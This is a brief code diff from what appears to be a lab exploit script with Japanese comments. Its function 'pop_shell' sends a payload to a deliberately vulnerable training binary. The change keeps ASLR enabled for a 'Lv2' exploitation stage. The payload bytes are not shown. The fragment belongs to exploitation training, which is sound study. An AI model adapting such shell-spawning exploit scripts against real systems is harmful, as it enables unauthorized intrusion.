@@ -58,7 +58,8 @@ def pop_shell():
     if any(b in WHITESPACE for b in payload):
         log.error("payload に空白バイト")
 
-    io = spawn("hello_vuln_aslr")     # ★ aslr=False を付けない = ASLR 有効のまま
+    # x64qemu.spawn() の既定は ASLR を切る（no_aslr=True）。Lv2 は ASLR 段階なので明示する。
+    io = spawn("hello_vuln_aslr", no_aslr=False)
     io.sendline(payload)
     io.shutdown("send")
     out = io.recvall(timeout=3)
